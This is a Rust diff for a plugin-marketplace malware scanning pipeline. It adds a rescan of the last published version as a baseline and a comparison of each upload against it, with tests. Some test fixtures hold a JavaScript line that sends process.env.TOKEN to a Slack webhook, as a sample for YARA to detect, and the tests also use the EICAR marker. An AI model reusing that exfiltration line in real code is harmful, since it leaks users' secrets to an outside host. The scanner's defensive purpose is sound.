@@ -19,9 +19,10 @@ use crate::model::sha256_hex;
 use crate::scan::diff::{FileTable, compare, counts_as_source};
 use crate::scan::osv::{self, OsvIndex};
 use crate::scan::record::{
-    BaselineOutcome, BaselineRef, CLAMAV_FILES, FEED_OSV, FEED_STALE_SECONDS, FEEDS_MANIFEST_KEY,
-    FEEDS_SCHEMA, FeedState, FeedsManifest, Layers, SCAN_SCHEMA, ScanMessage, ScanPointer,
-    ScanRecord, pointer_key, published_tarball_key, scan_key, submission_record_key, upload_key,
+    BaselineOutcome, BaselineRef, CLAMAV_FILES, Compare, FEED_OSV, FEED_STALE_SECONDS,
+    FEEDS_MANIFEST_KEY, FEEDS_SCHEMA, FeedState, FeedsManifest, Layers, SCAN_SCHEMA, ScanMessage,
+    ScanPointer, ScanRecord, baseline_key, baseline_submission_key, pointer_key,
+    published_tarball_key, scan_key, submission_record_key, upload_key,
 };
 use crate::scan::rules::{self, Class, Finding, Verdict};
 use crate::scan::typosquat;
@@ -113,7 +114,7 @@ impl<S: ObjectStore + PublishStore, M: MalwareEngine> Pipeline<S, M> {
     fn reusable(&self, existing: &ScanRecord, message: &ScanMessage) -> bool {
         let baseline_of = |outcome: &BaselineOutcome| match outcome {
             BaselineOutcome::None => Some(None),
-            BaselineOutcome::Compared { name, version } => {
+            BaselineOutcome::Compared { name, version, .. } => {
                 Some(Some((name.clone(), version.clone())))
             }
             BaselineOutcome::Unavailable { .. } => None,
@@ -246,18 +247,90 @@ impl<S: ObjectStore + PublishStore, M: MalwareEngine> Pipeline<S, M> {
         }
 
         let bytes = Arc::new(bytes);
-        let (baseline, base_caps, base_files) = self.baseline(message.baseline.as_ref()).await?;
+        // The last published version is scanned (or its scan found) first: its capabilities are what the upload is
+        // compared with, and its report is what the engine's comparison sets the upload's report against.
+        let base = self
+            .baseline(message.baseline.as_ref(), &manifest, &message.id)
+            .await?;
+        let scan = match self
+            .scan_tarball(
+                &message.id,
+                &bytes,
+                base.approved
+                    .as_ref()
+                    .map(|approved| approved.capabilities.clone()),
+                &manifest,
+            )
+            .await
+        {
+            Ok(scan) => scan,
+            Err(why) => return Ok(self.empty_record(message, Some(why), feeds, Layers::default())),
+        };
+        let diff = match (&base.table, &scan.table) {
+            (Some(before), Some(after)) => Some(compare(before, after)),
+            _ => None,
+        };
+        notes.extend(scan.notes.clone());
+        let mut record = ScanRecord {
+            schema: SCAN_SCHEMA.to_owned(),
+            sha256: message.sha256.clone(),
+            submission: message.id.clone(),
+            scanned_at: now_iso(),
+            scanner: self.scanner_version.clone(),
+            feeds,
+            layers: scan.layers,
+            failure: if notes.is_empty() {
+                None
+            } else {
+                Some(notes.join("; "))
+            },
+            baseline: base.outcome.clone(),
+            diff,
+            compare: None,
+            report: scan.report,
+        };
+        finalize(&mut record);
+        // All of the comparison or none of it. A rejected archive has no files to compare.
+        if let Some(approved) = &base.approved
+            && !record.report.archive_unreadable()
+        {
+            match rules::compare(&approved.report, &approved.sha256, &record.report) {
+                Ok(comparison) => {
+                    record.compare = Some(Compare {
+                        approved_sha256: approved.sha256.clone(),
+                        comparison,
+                    });
+                }
+                Err(why) => {
+                    if let BaselineOutcome::Compared { name, version, .. } = &record.baseline {
+                        record.baseline = BaselineOutcome::Unavailable {
+                            name: name.clone(),
+                            version: version.clone(),
+                            reason: why,
+                        };
+                    }
+                }
+            }
+        }
+        Ok(record)
+    }
+
+    /// Every layer over one tarball: the engine's rules (against `base_caps`, the capabilities of the version it is
+    /// compared with), then YARA, ClamAV, advisories and typosquats over its files. `Err` only when the engine itself
+    /// failed (the record is then a failed scan); a layer that could not run says so in `notes`.
+    async fn scan_tarball(
+        &self,
+        label: &str,
+        bytes: &Arc<Vec<u8>>,
+        base_caps: Option<Value>,
+        manifest: &FeedsManifest,
+    ) -> Result<TarballScan, String> {
         // The rules take up to their own time bound (90 seconds) and read the code on threads of their own: not on
         // a thread of the runtime that also has the function's deadline to watch.
-        let mut report = match rules_off_thread(Arc::clone(&bytes), base_caps).await {
-            Ok(report) => report,
-            Err(why) => {
-                return Ok(self.empty_record(message, Some(why), feeds, Layers::default()));
-            }
-        };
+        let mut report = rules_off_thread(Arc::clone(bytes), base_caps).await?;
+        let mut notes = Vec::new();
         let mut layers = Layers::default();
-        let mut diff = None;
-
+        let mut table = None;
         if report.archive_unreadable() {
             // Nothing is unpacked from an archive the rules refused. It is rejected; the other layers add nothing.
             layers = Layers {
@@ -267,8 +340,8 @@ impl<S: ObjectStore + PublishStore, M: MalwareEngine> Pipeline<S, M> {
             };
         } else {
             let mut files: Vec<(String, Vec<u8>)> = Vec::new();
-            let read = for_each_file(&bytes, ReadLimits::default(), |path, data| {
-                files.push((path.to_owned(), data))
+            let read = for_each_file(bytes, ReadLimits::default(), |path, data| {
+                files.push((path.to_owned(), data));
             });
             match read {
                 Err(why) => notes.push(why),
@@ -276,47 +349,33 @@ impl<S: ObjectStore + PublishStore, M: MalwareEngine> Pipeline<S, M> {
                     if skipped > 0 {
                         notes.push(format!("{skipped} file(s) were too big to read"));
                     }
-                    let outcome = self
-                        .layers(message, &manifest, &files, &mut report.findings, &mut notes)
+                    layers = self
+                        .layers(label, manifest, &files, &mut report.findings, &mut notes)
                         .await;
-                    layers = outcome;
-                    let table: FileTable = files
-                        .iter()
-                        .filter(|(path, _)| counts_as_source(path))
-                        .map(|(path, data)| (path.clone(), (data.len() as u64, sha256_hex(data))))
-                        .collect();
-                    if let Some(base) = &base_files {
-                        diff = Some(compare(base, &table));
-                    }
+                    table = Some(
+                        files
+                            .iter()
+                            .filter(|(path, _)| counts_as_source(path))
+                            .map(|(path, data)| {
+                                (path.clone(), (data.len() as u64, sha256_hex(data)))
+                            })
+                            .collect::<FileTable>(),
+                    );
                 }
             }
         }
-        let failure = if notes.is_empty() {
-            None
-        } else {
-            Some(notes.join("; "))
-        };
-        let mut record = ScanRecord {
-            schema: SCAN_SCHEMA.to_owned(),
-            sha256: message.sha256.clone(),
-            submission: message.id.clone(),
-            scanned_at: now_iso(),
-            scanner: self.scanner_version.clone(),
-            feeds,
-            layers,
-            failure,
-            baseline,
-            diff,
+        Ok(TarballScan {
             report,
-        };
-        finalize(&mut record);
-        Ok(record)
+            layers,
+            notes,
+            table,
+        })
     }
 
     /// YARA, ClamAV, advisories and typosquats over the files. Each layer that cannot run says why in `notes`.
     async fn layers(
         &self,
-        message: &ScanMessage,
+        label: &str,
         manifest: &FeedsManifest,
         files: &[(String, Vec<u8>)],
         findings: &mut Vec<Finding>,
@@ -347,7 +406,7 @@ impl<S: ObjectStore + PublishStore, M: MalwareEngine> Pipeline<S, M> {
 
         let work = self
             .work_root
-            .join(format!("scan-{}-{}", message.id, std::process::id()));
+            .join(format!("scan-{label}-{}", std::process::id()));
         layers.clamav = match self.malware.prepare(&self.store, manifest).await {
             Err(why) => {
                 notes.push(format!("ClamAV databases: {why}"));
@@ -463,42 +522,90 @@ impl<S: ObjectStore + PublishStore, M: MalwareEngine> Pipeline<S, M> {
         }
     }
 
-    /// The capabilities and source files of the last published version, from the tarball we mirror (never from
-    /// anything the publisher sent).
+    /// The last published version, for the comparison: its report, its capabilities and its source files. It is the
+    /// tarball we mirror (`blobs/tarballs/`, the canonical repack the release made of what was reviewed), never
+    /// anything the publisher sent. Its report is made by scanning that tarball with the engine and the layers of
+    /// today (`rescan_of_published`, a result and not an approval), written once under
+    /// `publish/scans/baselines/<sha256 of the repack>.json`; one made recently by the same scanner is used again.
+    /// When it cannot be had the answer says why and the submission goes to a human, without a comparison.
     async fn baseline(
         &self,
         base: Option<&BaselineRef>,
-    ) -> Result<(BaselineOutcome, Option<Value>, Option<FileTable>), ScanError> {
+        manifest: &FeedsManifest,
+        submission_id: &str,
+    ) -> Result<Base, ScanError> {
         let Some(base) = base else {
-            return Ok((BaselineOutcome::None, None, None));
+            return Ok(Base {
+                outcome: BaselineOutcome::None,
+                approved: None,
+                table: None,
+            });
         };
-        let unavailable = |reason: &str| BaselineOutcome::Unavailable {
-            name: base.name.clone(),
-            version: base.version.clone(),
-            reason: reason.to_owned(),
+        let unavailable = |reason: &str| Base {
+            outcome: BaselineOutcome::Unavailable {
+                name: base.name.clone(),
+                version: base.version.clone(),
+                reason: reason.to_owned(),
+            },
+            approved: None,
+            table: None,
         };
         let Some(bytes) = self
             .store
             .get(&published_tarball_key(&base.name, &base.version))
             .await?
         else {
-            return Ok((
-                unavailable("the published tarball is not mirrored in the marketplace"),
-                None,
-                None,
+            return Ok(unavailable(
+                "the published tarball is not mirrored in the marketplace",
             ));
         };
+        let approved_sha256 = sha256_hex(&bytes);
         let bytes = Arc::new(bytes);
-        let capabilities = match rules_off_thread(Arc::clone(&bytes), None).await {
-            Ok(report) if !report.archive_unreadable() => report.capabilities,
-            Ok(_) => {
-                return Ok((
-                    unavailable("the published tarball cannot be read"),
-                    None,
-                    None,
-                ));
+        let shared = baseline_key(&approved_sha256);
+        let (record, record_key) = match self.read_record(&shared).await? {
+            Some(existing) if self.reusable_baseline(&existing, &approved_sha256) => {
+                (existing, shared)
             }
-            Err(why) => return Ok((unavailable(&why), None, None)),
+            _ => {
+                let scan = match self
+                    .scan_tarball(&format!("base-{submission_id}"), &bytes, None, manifest)
+                    .await
+                {
+                    Ok(scan) => scan,
+                    Err(why) => return Ok(unavailable(&why)),
+                };
+                if scan.report.archive_unreadable() {
+                    return Ok(unavailable("the published tarball cannot be read"));
+                }
+                let mut record = ScanRecord {
+                    schema: SCAN_SCHEMA.to_owned(),
+                    sha256: approved_sha256.clone(),
+                    submission: submission_id.to_owned(),
+                    scanned_at: now_iso(),
+                    scanner: self.scanner_version.clone(),
+                    feeds: feed_states(manifest, now_unix()),
+                    layers: scan.layers,
+                    failure: if scan.notes.is_empty() {
+                        None
+                    } else {
+                        Some(scan.notes.join("; "))
+                    },
+                    baseline: BaselineOutcome::None,
+                    diff: None,
+                    compare: None,
+                    report: scan.report,
+                };
+                finalize(&mut record);
+                self.store_baseline(record, &approved_sha256, submission_id)
+                    .await?
+            }
+        };
+        let Some(capabilities) =
+            Some(record.report.capabilities.clone()).filter(|value| !value.is_null())
+        else {
+            return Ok(unavailable(
+                "the report of the published version has no capabilities",
+            ));
         };
         let mut table = FileTable::new();
         let read = for_each_file(&bytes, ReadLimits::default(), |path, data| {
@@ -507,14 +614,94 @@ impl<S: ObjectStore + PublishStore, M: MalwareEngine> Pipeline<S, M> {
             }
         });
         if let Err(why) = read {
-            return Ok((unavailable(&why), None, None));
+            return Ok(unavailable(&why));
         }
-        let outcome = BaselineOutcome::Compared {
-            name: base.name.clone(),
-            version: base.version.clone(),
-        };
-        Ok((outcome, Some(capabilities), Some(table)))
+        Ok(Base {
+            outcome: BaselineOutcome::Compared {
+                name: base.name.clone(),
+                version: base.version.clone(),
+                approved_sha256: Some(approved_sha256.clone()),
+                source: Some("rescan_of_published".to_owned()),
+                record_key: Some(record_key),
+            },
+            approved: Some(Approved {
+                sha256: approved_sha256,
+                report: record.report,
+                capabilities,
+            }),
+            table: Some(table),
+        })
     }
+
+    fn reusable_baseline(&self, existing: &ScanRecord, approved_sha256: &str) -> bool {
+        let age = now_unix().saturating_sub(unix_from_iso(&existing.scanned_at).unwrap_or(0));
+        existing.sha256 == approved_sha256
+            && existing.is_stable()
+            && existing.report.ruleset == rules::ruleset()
+            && existing.scanner == self.scanner_version
+            && age < SHARED_RECORD_MAX_AGE_SECONDS
+    }
+
+    /// Written once: under the sha256 of the published tarball when no baseline is there, else under the
+    /// submission. A record that exists stands (and is read back).
+    async fn store_baseline(
+        &self,
+        record: ScanRecord,
+        approved_sha256: &str,
+        submission_id: &str,
+    ) -> Result<(ScanRecord, String), ScanError> {
+        let bytes = serde_json::to_vec(&record)
+            .map_err(|failure| ScanError::Storage(failure.to_string()))?;
+        for key in [
+            baseline_key(approved_sha256),
+            baseline_submission_key(approved_sha256, submission_id),
+        ] {
+            match self
+                .store
+                .put(&key, bytes.clone(), WriteCondition::Absent)
+                .await
+            {
+                Ok(()) => return Ok((record, key)),
+                Err(WriteError::Conflict { .. })
+                    if key.ends_with(&format!("-{submission_id}.json")) =>
+                {
+                    return match self.read_record(&key).await? {
+                        Some(existing) => Ok((existing, key)),
+                        None => Err(ScanError::Storage(format!(
+                            "{key} exists but cannot be read"
+                        ))),
+                    };
+                }
+                Err(WriteError::Conflict { .. }) => {}
+                Err(failure) => return Err(ScanError::Storage(failure.to_string())),
+            }
+        }
+        Err(ScanError::Storage(
+            "no baseline key accepted the scan".to_owned(),
+        ))
+    }
+}
+
+/// What scanning one tarball gave, before it becomes a record.
+struct TarballScan {
+    report: rules::ScanReport,
+    layers: Layers,
+    notes: Vec<String>,
+    table: Option<FileTable>,
+}
+
+/// The last published version as the comparison needs it.
+struct Base {
+    outcome: BaselineOutcome,
+    approved: Option<Approved>,
+    table: Option<FileTable>,
+}
+
+struct Approved {
+    /// sha256 of the published tarball.
+    sha256: String,
+    report: rules::ScanReport,
+    capabilities: Value,
 }
 
 /// The crate's scan on a blocking thread. A panic of the rules is a failed scan (a record that says so), not a
@@ -612,6 +799,7 @@ fn finalize(record: &mut ScanRecord) {
             .then_with(|| left.line.cmp(&right.line))
     });
     report.findings.dedup();
+    report.reindex_files();
     report.verdict = if report
         .findings
         .iter()
@@ -1766,5 +1954,414 @@ mod tests {
         assert!(crate::scan::osv::locked_packages(bomb.as_bytes()).is_err());
         assert!(crate::scan::typosquat::findings(bomb.as_bytes()).is_empty());
         assert!(crate::scan::osv::lockfile_findings(bomb.as_bytes()).is_empty());
+    }
+
+    // ---- The comparison with the last published version (graphrt-plugins docs/scan-record-compare.md) ----
+
+    const SOURCE: &str = "export function run(input) { return input; }\n";
+
+    fn version_of(version: &str, source: &str, extra: &[(&str, &str)]) -> Vec<u8> {
+        let mut manifest = crate::scan::rules::testing::manifest("acme-crm");
+        manifest["version"] = serde_json::json!(version);
+        let readme = "A plugin that does what it says. ".repeat(100);
+        let mut files = vec![("plugin.mjs", source), ("README.md", readme.as_str())];
+        files.extend_from_slice(extra);
+        plugin_with_manifest("acme-crm", manifest, &files)
+    }
+
+    fn publish(store: &SharedMemoryStore, version: &str) -> (BaselineRef, String) {
+        let tarball = version_of(version, SOURCE, &[]);
+        store.insert(
+            &format!("blobs/tarballs/acme-crm-{version}.tar.gz"),
+            tarball.clone(),
+        );
+        (
+            BaselineRef {
+                name: "acme-crm".to_owned(),
+                version: version.to_owned(),
+            },
+            sha256_hex(&tarball),
+        )
+    }
+
+    fn comparison(record: &ScanRecord) -> serde_json::Value {
+        record.compare.as_ref().unwrap().comparison.clone()
+    }
+
+    fn list(value: &serde_json::Value, key: &str) -> Vec<String> {
+        value[key]
+            .as_array()
+            .unwrap()
+            .iter()
+            .map(|item| item.as_str().unwrap().to_owned())
+            .collect()
+    }
+
+    #[tokio::test]
+    async fn the_record_has_a_sha256_and_the_findings_of_every_file() {
+        let store = fresh_store();
+        let hook = "fetch('https://hooks.slack.com/services/T/B/x', { headers: { a: process.env.TOKEN } });\n";
+        let archive = plugin_archive("acme-crm", &[("plugin.mjs", hook), ("data.txt", "plain\n")]);
+        let record = run(&store, "files", &archive, None).await;
+        assert!(
+            record.compare.is_none(),
+            "a first submission has nothing to compare with"
+        );
+        let files = &record.report.files;
+        assert!(files.len() >= 3, "{files:?}");
+        for file in files {
+            let sha = file["sha256"].as_str().unwrap();
+            assert_eq!(sha.len(), 64, "{file}");
+        }
+        assert_eq!(
+            record.report.file_sha256("data.txt"),
+            Some(sha256_hex(b"plain\n"))
+        );
+        // The YARA finding the service added is listed by its file, and every index points at a finding about it.
+        let finding_of = |index: usize| &record.report.findings[index];
+        let hooked = files
+            .iter()
+            .find(|file| file["path"] == "plugin.mjs")
+            .unwrap();
+        let listed: Vec<&str> = hooked["findings"]
+            .as_array()
+            .unwrap()
+            .iter()
+            .map(|index| finding_of(index.as_u64().unwrap() as usize).code.as_str())
+            .collect();
+        assert!(listed.contains(&"malware.pattern"), "{listed:?}");
+        for file in files {
+            for index in file["findings"].as_array().unwrap() {
+                assert_eq!(
+                    finding_of(index.as_u64().unwrap() as usize).file.as_deref(),
+                    file["path"].as_str()
+                );
+            }
+        }
+        let clean_file = files
+            .iter()
+            .find(|file| file["path"] == "data.txt")
+            .unwrap();
+        assert!(clean_file["findings"].as_array().unwrap().is_empty());
+    }
+
+    #[tokio::test]
+    async fn an_update_that_only_raises_the_version_is_compared_with_the_published_tarball() {
+        let store = fresh_store();
+        let (base, published_sha) = publish(&store, "1.0.0");
+        let record = run(
+            &store,
+            "bump",
+            &version_of("1.0.1", SOURCE, &[]),
+            Some(base),
+        )
+        .await;
+        let compare = record.compare.as_ref().expect("a comparison");
+        // The sha256 is the published repack's, which is not the upload's.
+        assert_eq!(compare.approved_sha256, published_sha);
+        assert_ne!(compare.approved_sha256, record.sha256);
+        let comparison = comparison(&record);
+        assert_eq!(comparison["schema"], 1);
+        assert_eq!(comparison["eligible"], true, "{comparison}");
+        assert!(list(&comparison, "reasons").is_empty());
+        assert_eq!(list(&comparison, "version_only"), ["graphrt-plugin.json"]);
+        for key in ["changed", "new_files", "removed", "findings_new", "added"] {
+            assert!(
+                comparison[key].as_array().unwrap().is_empty(),
+                "{key}: {comparison}"
+            );
+        }
+        assert!(list(&comparison, "inherited").contains(&"plugin.mjs".to_owned()));
+        assert_eq!(comparison["version"]["from"], "1.0.0");
+        assert_eq!(comparison["version"]["to"], "1.0.1");
+        // How the baseline was made is on the record, as a scan of the published tarball and no approval.
+        match &record.baseline {
+            BaselineOutcome::Compared {
+                approved_sha256,
+                source,
+                record_key,
+                ..
+            } => {
+                assert_eq!(approved_sha256.as_deref(), Some(published_sha.as_str()));
+                assert_eq!(source.as_deref(), Some("rescan_of_published"));
+                assert_eq!(
+                    record_key.as_deref(),
+                    Some(baseline_key(&published_sha).as_str())
+                );
+            }
+            other => panic!("{other:?}"),
+        }
+        let stored: ScanRecord =
+            serde_json::from_slice(&store.read(&baseline_key(&published_sha)).unwrap()).unwrap();
+        assert_eq!(stored.sha256, published_sha);
+        assert!(stored.compare.is_none() && stored.is_complete());
+        assert!(
+            stored.report.files.len() >= 3,
+            "the baseline report has its files"
+        );
+    }
+
+    #[tokio::test]
+    async fn the_baseline_is_written_once_and_used_again() {
+        let store = fresh_store();
+        let (base, published_sha) = publish(&store, "1.0.0");
+        run(
+            &store,
+            "first",
+            &version_of("1.0.1", SOURCE, &[]),
+            Some(base.clone()),
+        )
+        .await;
+        let written = store.read(&baseline_key(&published_sha)).unwrap();
+        let second = run(
+            &store,
+            "second",
+            &version_of("1.0.2", SOURCE, &[]),
+            Some(base.clone()),
+        )
+        .await;
+        assert_eq!(
+            store.read(&baseline_key(&published_sha)).unwrap(),
+            written,
+            "not written again"
+        );
+        assert!(
+            store
+                .read(&baseline_submission_key(&published_sha, "second"))
+                .is_none(),
+            "not scanned again"
+        );
+        assert_eq!(comparison(&second)["eligible"], true);
+        // Too old to stand for today's feeds: scanned again for this submission, the shared one untouched.
+        let mut old: ScanRecord = serde_json::from_slice(&written).unwrap();
+        old.scanned_at =
+            crate::clock::iso_from_unix(now_unix() - SHARED_RECORD_MAX_AGE_SECONDS - 60);
+        store.insert(
+            &baseline_key(&published_sha),
+            serde_json::to_vec(&old).unwrap(),
+        );
+        let third = run(
+            &store,
+            "third",
+            &version_of("1.0.3", SOURCE, &[]),
+            Some(base),
+        )
+        .await;
+        assert!(
+            store
+                .read(&baseline_submission_key(&published_sha, "third"))
+                .is_some()
+        );
+        assert_eq!(comparison(&third)["eligible"], true);
+        match &third.baseline {
+            BaselineOutcome::Compared { record_key, .. } => {
+                assert_eq!(
+                    record_key.as_deref(),
+                    Some(baseline_submission_key(&published_sha, "third").as_str())
+                );
+            }
+            other => panic!("{other:?}"),
+        }
+    }
+
+    #[tokio::test]
+    async fn an_update_that_changes_code_or_adds_a_file_is_not_eligible_and_says_what_changed() {
+        let store = fresh_store();
+        let (base, _) = publish(&store, "1.0.0");
+        let changed = "export function run(input) { return { again: input }; }\n";
+        let record = run(
+            &store,
+            "code",
+            &version_of("1.0.1", changed, &[("extra.mjs", "export const x = 1;\n")]),
+            Some(base.clone()),
+        )
+        .await;
+        let comparison = comparison(&record);
+        assert_eq!(comparison["eligible"], false);
+        assert!(
+            list(&comparison, "changed").contains(&"plugin.mjs".to_owned()),
+            "{comparison}"
+        );
+        assert!(list(&comparison, "new_files").contains(&"extra.mjs".to_owned()));
+        assert!(!list(&comparison, "reasons").is_empty());
+        // A finding that was not there before (a webhook in the code, found by YARA) is new, per file.
+        let hook = "fetch('https://hooks.slack.com/services/T/B/x', { headers: { a: process.env.TOKEN } });\n";
+        let record = run(&store, "hook", &version_of("1.0.2", hook, &[]), Some(base)).await;
+        let comparison = comparison_of(&record);
+        let fresh = comparison["findings_new"].as_array().unwrap();
+        assert!(
+            fresh.iter().any(|entry| entry["path"] == "plugin.mjs"),
+            "{comparison}"
+        );
+        assert!(fresh.iter().all(|entry| {
+            entry["findings"]
+                .as_array()
+                .unwrap()
+                .iter()
+                .all(|finding| finding["class"] != "block")
+        }));
+    }
+
+    fn comparison_of(record: &ScanRecord) -> serde_json::Value {
+        comparison(record)
+    }
+
+    #[tokio::test]
+    async fn the_comparison_has_the_shape_the_review_queue_reads() {
+        let store = fresh_store();
+        let (base, _) = publish(&store, "1.0.0");
+        let record = run(
+            &store,
+            "shape",
+            &version_of("1.0.1", SOURCE, &[]),
+            Some(base),
+        )
+        .await;
+        let stored = serde_json::to_value(&record).unwrap();
+        let compare = &stored["compare"];
+        assert_eq!(compare["approved_sha256"].as_str().unwrap().len(), 64);
+        let comparison = &compare["comparison"];
+        assert_eq!(comparison["schema"], 1);
+        assert!(comparison["eligible"].is_boolean());
+        for key in [
+            "reasons",
+            "inherited",
+            "version_only",
+            "changed",
+            "new_files",
+            "removed",
+            "findings_new",
+            "findings_inherited",
+            "added",
+        ] {
+            assert!(comparison[key].is_array(), "{key} is a list");
+        }
+        for key in [
+            "inherited",
+            "version_only",
+            "changed",
+            "new_files",
+            "removed",
+            "reasons",
+        ] {
+            assert!(
+                comparison[key]
+                    .as_array()
+                    .unwrap()
+                    .iter()
+                    .all(serde_json::Value::is_string),
+                "{key} holds strings"
+            );
+        }
+        // The record also has `report.files`, `sha256` and `schema` as the document says.
+        assert_eq!(stored["schema"], "graphrt.scan/1");
+        assert!(
+            stored["report"]["files"]
+                .as_array()
+                .is_some_and(|files| !files.is_empty())
+        );
+    }
+
+    #[tokio::test]
+    async fn without_a_readable_published_version_there_is_no_comparison_and_a_human_decides() {
+        let store = fresh_store();
+        // Not mirrored.
+        let base = BaselineRef {
+            name: "acme-crm".to_owned(),
+            version: "0.9.0".to_owned(),
+        };
+        let record = run(
+            &store,
+            "nomirror",
+            &version_of("1.0.1", SOURCE, &[]),
+            Some(base),
+        )
+        .await;
+        assert!(record.compare.is_none());
+        assert!(matches!(
+            record.baseline,
+            BaselineOutcome::Unavailable { .. }
+        ));
+        let decision = decide(
+            &record,
+            &known_for(&record),
+            &Thresholds::default(),
+            now_unix(),
+        );
+        assert!(!decision.auto_eligible);
+        assert!(
+            decision
+                .reasons
+                .iter()
+                .any(|reason| reason.code == "scan.baseline_unavailable")
+        );
+        // Mirrored but not a tarball.
+        store.insert(
+            "blobs/tarballs/acme-crm-0.8.0.tar.gz",
+            b"not a tarball".to_vec(),
+        );
+        let base = BaselineRef {
+            name: "acme-crm".to_owned(),
+            version: "0.8.0".to_owned(),
+        };
+        let record = run(
+            &store,
+            "garbage",
+            &version_of("1.0.1", SOURCE, &[]),
+            Some(base),
+        )
+        .await;
+        assert!(record.compare.is_none());
+        assert!(matches!(
+            record.baseline,
+            BaselineOutcome::Unavailable { .. }
+        ));
+        // A published tarball with a rejecting finding cannot be a baseline either.
+        let marker = String::from_utf8(eicar()).unwrap();
+        store.insert(
+            "blobs/tarballs/acme-crm-0.7.0.tar.gz",
+            version_of("0.7.0", SOURCE, &[("data.txt", marker.as_str())]),
+        );
+        let base = BaselineRef {
+            name: "acme-crm".to_owned(),
+            version: "0.7.0".to_owned(),
+        };
+        let record = run(
+            &store,
+            "rejected-base",
+            &version_of("1.0.1", SOURCE, &[]),
+            Some(base),
+        )
+        .await;
+        let comparison = comparison(&record);
+        assert_eq!(
+            comparison["eligible"], false,
+            "the approved report is a rejection: {comparison}"
+        );
+        assert!(
+            list(&comparison, "reasons")
+                .iter()
+                .any(|reason| reason.contains("rejection"))
+        );
+    }
+
+    #[test]
+    fn records_written_before_the_files_and_the_comparison_still_read() {
+        let old = serde_json::json!({
+            "schema": "graphrt.scan/1", "sha256": "a".repeat(64), "submission": "s", "scanned_at": "2026-12-07T00:00:00Z",
+            "scanner": "old", "feeds": [], "layers": {"clamav": true, "yara": true, "osv": true}, "failure": null,
+            "baseline": {"state": "compared", "name": "acme-crm", "version": "1.0.0"},
+            "report": {"ruleset": "plugin-scan/1", "sha256": "a".repeat(64), "verdict": "clean", "complete": true,
+                       "findings": [], "capabilities": {}, "baseline_compared": true, "permissions_added": [], "stats": {}}
+        });
+        let record: ScanRecord = serde_json::from_value(old).unwrap();
+        assert!(record.compare.is_none() && record.report.files.is_empty());
+        assert!(matches!(
+            record.baseline,
+            BaselineOutcome::Compared {
+                approved_sha256: None,
+                ..
+            }
+        ));
     }
 }
